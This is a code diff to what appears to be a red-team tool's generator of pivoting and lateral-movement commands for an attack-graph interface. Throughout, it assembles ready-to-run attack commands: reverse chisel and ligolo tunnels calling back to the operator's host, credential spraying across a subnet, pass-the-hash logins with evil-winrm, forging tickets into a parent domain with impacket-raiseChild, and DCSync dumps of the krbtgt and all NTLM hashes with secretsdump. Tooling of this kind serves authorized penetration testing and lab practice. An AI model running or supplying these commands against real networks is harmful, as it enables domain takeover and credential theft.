@@ -4,13 +4,34 @@ import { safeCopyToClipboard, playCyberSound } from './helpers';
 export interface PivotCommandOptions {
   user?: string;
   domain?: string;
+  /** Domain of the source (pivot) machine, used as the child domain of a parent-child trust. */
+  sourceDomain?: string;
   hash?: string;
   password?: string;
+  /** OS of the pivot host, so the agent/client line uses the right binary. */
+  pivotOs?: string;
+}
+
+/** SOCKS port used by every tunnel that does not take its own port from the edge. */
+const SOCKS_PORT = '1080';
+/** Chisel server port: off 8000 so it never clashes with `python3 -m http.server 8000`. */
+const CHISEL_PORT = '8001';
+const SCAN_PORTS = '22,80,135,139,445,3389,5985';
+
+/** The /24 around an IPv4 address, e.g. 172.16.5.20 -> 172.16.5.0/24 (the usual lab subnet). */
+function subnetOf(ip: string): string {
+  const m = /^(\d{1,3})\.(\d{1,3})\.(\d{1,3})\.\d{1,3}$/.exec(ip);
+  return m ? `${m[1]}.${m[2]}.${m[3]}.0/24` : `${ip}/${ip.includes(':') ? 128 : 32}`;
+}
+
+function proxyConf(port: string): string {
+  return `# Last line of [ProxyList] in /etc/proxychains4.conf:\nsocks5 127.0.0.1 ${port}`;
 }
 
 /**
- * Real-time pivot & lateral movement command generator.
- * Synchronizes with active HUD variables (lhost, lport) and edge topologies.
+ * Pivot and lateral movement commands for one graph edge.
+ * The edge runs from the source (the pivot host you control) to the target (the host you reach through it).
+ * Uses the HUD variables (lhost, lport) and the credentials in options.
  */
 export function generatePivotCommands(
   edge: AttackGraphEdge,
@@ -21,153 +42,141 @@ export function generatePivotCommands(
   options?: PivotCommandOptions
 ): PivotCommandSet {
   const activeLhost = (lhost && lhost.trim()) ? lhost.trim() : '10.10.14.X';
-  const activePort = edge.port ? String(edge.port) : ((lport && lport.trim()) ? lport.trim() : '1080');
+  const listenPort = (lport && lport.trim()) ? lport.trim() : '4444';
   const srcIp = (sourceIp && sourceIp.trim()) ? sourceIp.trim() : (edge.sourceId || '10.10.10.X');
   const tgtIp = (targetIp && targetIp.trim()) ? targetIp.trim() : (edge.targetId || '10.10.10.Y');
+  const isWindowsPivot = /windows/i.test(options?.pivotOs || '');
 
   const user = options?.user || 'Administrator';
   const domain = options?.domain || 'corp.local';
-  const hash = options?.hash || 'HASH';
+  const childDomain = options?.sourceDomain || domain;
   const password = options?.password || 'Password123!';
+  const hash = options?.hash;
+  // Password or NT hash, in the syntax each tool expects.
+  const nxcAuth = hash ? `-H ${hash}` : `-p '${password}'`;
+  const winrmAuth = hash ? `-H ${hash}` : `-p '${password}'`;
+  const impacketTarget = hash
+    ? `-hashes :${hash} '${domain}/${user}'@${tgtIp}`
+    : `'${domain}/${user}:${password}'@${tgtIp}`;
+  const throughPivot = `# If ${tgtIp} is only reachable through a pivot, put "proxychains4 -q" in front of these commands.\n${proxyConf(SOCKS_PORT)}`;
 
   switch (edge.type) {
     case 'pivot-ssh': {
+      const socks = edge.port ? String(edge.port) : SOCKS_PORT;
       const sshUser = options?.user || 'root';
-      const listener = `ssh -N -D ${activePort} ${sshUser}@${srcIp}`;
-      const client = `# (SSH Dynamic SOCKS proxy terminates on local client; forwards traffic through ${srcIp})`;
-      const proxychains = `socks5 127.0.0.1 ${activePort}`;
-      const verify = `proxychains4 curl -s -I http://${tgtIp}`;
+      const ssh = `ssh -N -D 127.0.0.1:${socks} ${sshUser}@${srcIp}`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: listener,
+        listenerCommand: `# On your machine: opens a SOCKS proxy on 127.0.0.1:${socks} that exits from ${srcIp}\n${ssh}`,
+        clientCommand: `# Nothing to run on ${srcIp}: it only needs SSH access.`,
+        proxychainsSnippet: proxyConf(socks),
+        verificationCommand: `proxychains4 -q nmap -sT -Pn -n -p ${SCAN_PORTS} ${tgtIp}`,
+        quickCopyText: ssh,
       };
     }
 
     case 'pivot-chisel': {
-      const listener = `chisel server -p 8000 --reverse`;
-      const client = `chisel client ${activeLhost}:8000 R:${activePort}:socks`;
-      const proxychains = `socks5 127.0.0.1 ${activePort}`;
-      const verify = `proxychains4 curl -s -I http://${tgtIp}`;
+      const server = edge.port ? String(edge.port) : CHISEL_PORT;
+      const run = `./chisel server -p ${server} --reverse`;
+      const client = isWindowsPivot
+        ? `.\\chisel.exe client ${activeLhost}:${server} R:${SOCKS_PORT}:socks`
+        : `./chisel client ${activeLhost}:${server} R:${SOCKS_PORT}:socks`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: listener,
+        listenerCommand: `# On your machine:\n${run}`,
+        clientCommand: `# On ${srcIp}: opens a SOCKS proxy on your machine at 127.0.0.1:${SOCKS_PORT}\n${client}\n\n# Optional: also expose ${tgtIp}:80 on your machine at 127.0.0.1:8080\n${client.replace(` R:${SOCKS_PORT}:socks`, ` R:8080:${tgtIp}:80`)}`,
+        proxychainsSnippet: proxyConf(SOCKS_PORT),
+        verificationCommand: `proxychains4 -q nmap -sT -Pn -n -p ${SCAN_PORTS} ${tgtIp}`,
+        quickCopyText: run,
       };
     }
 
     case 'pivot-ligolo': {
-      const listener = `ligolo-proxy -selfcert`;
-      const client = `agent.exe -connect ${activeLhost}:11601 -ignore-cert`;
-      const proxychains = `# Ligolo-ng Layer 3 TUN Setup:\nsudo ip tuntap add user $(whoami) mode tun ligolo\nsudo ip link set ligolo up\nsudo ip route add ${tgtIp}/32 dev ligolo`;
-      const verify = `ping -c 2 ${tgtIp}`;
+      const proxyPort = edge.port ? String(edge.port) : '11601';
+      const run = `sudo ./proxy -selfcert -laddr 0.0.0.0:${proxyPort}`;
+      const agent = isWindowsPivot
+        ? `.\\agent.exe -connect ${activeLhost}:${proxyPort} -ignore-cert`
+        : `./agent -connect ${activeLhost}:${proxyPort} -ignore-cert`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: listener,
+        listenerCommand: `# On your machine (ligolo-ng v0.6+; the proxy creates the TUN interface):\n${run}`,
+        clientCommand: `# On ${srcIp}:\n${agent}`,
+        proxychainsSnippet: `# No proxychains needed. In the ligolo proxy console:\nsession\ninterface_create --name ligolo\ninterface_add_route --name ligolo --route ${subnetOf(tgtIp)}\ntunnel_start --tun ligolo\n\n# To catch a reverse shell from the internal network, send it to ${srcIp}:${listenPort} and add:\nlistener_add --addr 0.0.0.0:${listenPort} --to 127.0.0.1:${listenPort} --tcp`,
+        verificationCommand: `nmap -sT -Pn -n -p ${SCAN_PORTS} ${tgtIp}`,
+        quickCopyText: run,
       };
     }
 
     case 'pivot-socks5': {
-      const listener = `# SOCKS5 Dynamic Proxy listening on port ${activePort}`;
-      const client = `# Route traffic through SOCKS5 proxy towards target ${tgtIp}`;
-      const proxychains = `socks5 127.0.0.1 ${activePort}`;
-      const verify = `proxychains4 nmap -sT -Pn -p 22,80,445 ${tgtIp}`;
+      const socks = edge.port ? String(edge.port) : SOCKS_PORT;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: proxychains,
+        listenerCommand: `# On your machine: check the SOCKS proxy (from ssh -D, chisel and the like) is listening\nss -ltn | grep ':${socks} '`,
+        clientCommand: `# Nothing to run on the pivot once the proxy is up.`,
+        proxychainsSnippet: proxyConf(socks),
+        verificationCommand: `proxychains4 -q nmap -sT -Pn -n -p ${SCAN_PORTS} ${tgtIp}`,
+        quickCopyText: `socks5 127.0.0.1 ${socks}`,
       };
     }
 
     case 'ad-trust-bidirectional': {
-      const listener = `nltest /domain_trusts /all_trusts`;
-      const client = `bloodhound-python -u '${user}' -p '${password}' -d '${domain.toUpperCase()}' -dc ${srcIp} -c All`;
-      const proxychains = `# Route through pivot if across subnets:\nsocks5 127.0.0.1 ${activePort}`;
-      const verify = `nltest /dsgetdc:${domain.toUpperCase()} /server:${tgtIp}`;
+      const list = `nltest /domain_trusts /all_trusts`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: listener,
+        listenerCommand: `# In a shell on a Windows host joined to ${domain}:\n${list}`,
+        clientCommand: `# On your machine: collect both domains for BloodHound (uses ${srcIp} as DNS)\nbloodhound-python -u '${user}' -p '${password}' -d ${domain} -ns ${srcIp} -c All --zip`,
+        proxychainsSnippet: throughPivot,
+        verificationCommand: `# Check your account works across the trust:\nnxc ldap ${tgtIp} -u '${user}' ${nxcAuth} -d ${domain}`,
+        quickCopyText: list,
       };
     }
 
     case 'ad-trust-parent-child': {
-      const listener = `mimikatz # kerberos::golden /user:Administrator /domain:child.${domain} /sid:S-1-5-21-CHILD /sids:S-1-5-21-ROOT-519 /krbtgt:HASH /ticket:golden.kirbi`;
-      const client = `mimikatz # kerberos::ptt golden.kirbi`;
-      const proxychains = `socks5 127.0.0.1 ${activePort}`;
-      const verify = `dir \\\\${tgtIp}\\c$`;
+      const childCreds = hash ? `-hashes :${hash} ${childDomain}/${user}` : `${childDomain}/${user}:'${password}'`;
+      const raise = `impacket-raiseChild ${childCreds} -target-exec ${tgtIp}`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: listener,
+        listenerCommand: `# On your machine, with Domain Admin credentials in the child domain ${childDomain}.\n# Forges a ticket with the parent's Enterprise Admins SID and opens a shell on ${tgtIp}:\n${raise}`,
+        clientCommand: `# To do it by hand instead, read the child domain SID first:\nimpacket-lookupsid ${hash ? `-hashes :${hash} ${childDomain}/${user}@${srcIp}` : `${childDomain}/${user}:'${password}'@${srcIp}`} 0`,
+        proxychainsSnippet: throughPivot,
+        verificationCommand: `# raiseChild prints the parent's Administrator NT hash. Check it (replace <nt-hash>):\nnxc smb ${tgtIp} -u Administrator -H <nt-hash>`,
+        quickCopyText: raise,
       };
     }
 
     case 'lateral-cred-reuse': {
-      const listener = `netexec smb ${tgtIp} -u '${user}' -p '${password}'`;
-      const client = `netexec smb ${tgtIp} -u '${user}' -p '${password}' --shares`;
-      const proxychains = `socks5 127.0.0.1 ${activePort}`;
-      const verify = `netexec smb ${tgtIp} -u '${user}' -p '${password}' --exec-method smbexec -x 'whoami'`;
+      const spray = `nxc smb ${subnetOf(tgtIp)} -u '${user}' ${nxcAuth} --continue-on-success`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: listener,
+        listenerCommand: `# On your machine: where else do these credentials work? (add --local-auth for local accounts)\n${spray}`,
+        clientCommand: `nxc smb ${tgtIp} -u '${user}' ${nxcAuth} --shares`,
+        proxychainsSnippet: throughPivot,
+        verificationCommand: `# Needs admin rights on ${tgtIp} (shown as Pwn3d!):\nnxc smb ${tgtIp} -u '${user}' ${nxcAuth} -x whoami`,
+        quickCopyText: spray,
       };
     }
 
     case 'lateral-pth-winrm': {
-      const cmd = `evil-winrm -i ${tgtIp} -u ${user} -H ${hash}`;
-      const listener = cmd;
-      const client = cmd;
-      const proxychains = `socks5 127.0.0.1 ${activePort}`;
-      const verify = cmd;
+      const shell = `evil-winrm -i ${tgtIp} -u '${user}' ${winrmAuth}`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: cmd,
+        listenerCommand: `# On your machine: check WinRM access first (Pwn3d! means you can log in)\nnxc winrm ${tgtIp} -u '${user}' ${nxcAuth}`,
+        clientCommand: `# Then open a PowerShell session:\n${shell}`,
+        proxychainsSnippet: throughPivot,
+        verificationCommand: `# In the evil-winrm session:\nwhoami /groups`,
+        quickCopyText: shell,
       };
     }
 
     case 'domain-admin-path': {
-      const listener = `secretsdump.py '${domain}/${user}:${password}'@${tgtIp} -just-dc-user krbtgt`;
-      const client = `bloodhound-python -u '${user}' -p '${password}' -d '${domain.toUpperCase()}' -dc ${tgtIp} -c All`;
-      const proxychains = `socks5 127.0.0.1 ${activePort}`;
-      const verify = `secretsdump.py '${domain}/${user}:${password}'@${tgtIp} -just-dc`;
+      const dump = `impacket-secretsdump ${impacketTarget} -just-dc-user krbtgt`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
-        verificationCommand: verify,
-        quickCopyText: listener,
+        listenerCommand: `# On your machine, with Domain Admin (or DCSync) rights against the DC ${tgtIp}:\n${dump}`,
+        clientCommand: `# Map the paths to Domain Admin first:\nbloodhound-python -u '${user}' -p '${password}' -d ${domain} -ns ${tgtIp} -c All --zip`,
+        proxychainsSnippet: throughPivot,
+        verificationCommand: `impacket-secretsdump ${impacketTarget} -just-dc-ntlm`,
+        quickCopyText: dump,
       };
     }
 
     default: {
-      const listener = `# Custom Pivot / Lateral Movement: ${edge.type}`;
-      const client = `# Target: ${tgtIp}`;
-      const proxychains = `socks5 127.0.0.1 ${activePort}`;
-      const verify = `ping -c 2 ${tgtIp}`;
+      const verify = `nmap -sT -Pn -n -p ${SCAN_PORTS} ${tgtIp}`;
       return {
-        listenerCommand: listener,
-        clientCommand: client,
-        proxychainsSnippet: proxychains,
+        listenerCommand: `# Custom link: ${edge.type}`,
+        clientCommand: `# Target: ${tgtIp}`,
+        proxychainsSnippet: throughPivot,
         verificationCommand: verify,
         quickCopyText: verify,
       };
